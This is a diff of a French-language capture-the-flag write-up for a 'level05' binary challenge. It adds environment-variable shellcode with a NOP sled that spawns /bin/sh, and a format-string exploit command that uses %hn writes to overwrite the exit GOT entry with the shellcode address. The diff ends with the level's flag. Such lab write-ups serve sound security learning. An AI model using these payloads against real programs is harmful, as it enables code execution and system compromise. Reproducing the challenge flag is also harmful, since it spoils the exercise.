@@ -31,7 +31,7 @@ Cela nous embetes un peu parce que notre shellcode il a des characteres minuscul
 Heureusement nous pouvons utiliser une strategie que nous n'avions encore jamais utiliser, cacher son shellcode dans son ENV.
 
 ```bash
-export HACK=$(python -c 'print "\x90"*200 + "\x6a\x0b\x58\x99\x52\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x31\xc9\xcd\x80"')
+export HACK=$(python -c 'print "\x90"*2000 + "\x6a\x0b\x58\x99\x52\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x31\xc9\xcd\x80"')
 ```
 
 On cree un bon nopsled afin de pouvoir etre large en visant notre shellcode, puis on le rajoute, cool !
@@ -73,5 +73,23 @@ AAAABBBB , %1$x, %2$x, %3$x,`%4$x,%5$x,%6$x,%7$x,%8$x,%9$x,%10$x,%11$x,%12$x,%13
 Les 61 et 62 c'est nos A et B xor,
 10 et 11 arguments d'apres printf lui meme !
 
+Ce qui nous donne la commande
 
+```bash
+(python -c 'print("\xe0\x97\x04\x08" + "\xe2\x97\x04\x08" + "%55305c" + "%10$hn" + "%10222c" + "%11$hn")'; cat) | ./level05
 ```
+\xe0\x97\x04\x08 et \xe2\x97\x04\x08 sont les deux parties de notre addresse d'exit (080497e0)
+
+Ils seront traites comme le 10 et 11 arguments.
+Nous voulons les rempacer par notre addresse de notre shellcode.
+0xffffd811
+
+Qui a donc dieux moitier, ffff (65535) et d811 (55313)
+Utilisant hn qui permet d'ecrire le nombre de bytes ecris a l'addresse memoire donnes en argument, nous remplacons GOT par notre shellcode et ouvrons notre shell !
+
+flag:
+```
+h4GtNnaMs2kZFN92ymTr2DcJHAzMfzLW25Ep59mq
+```
+
+
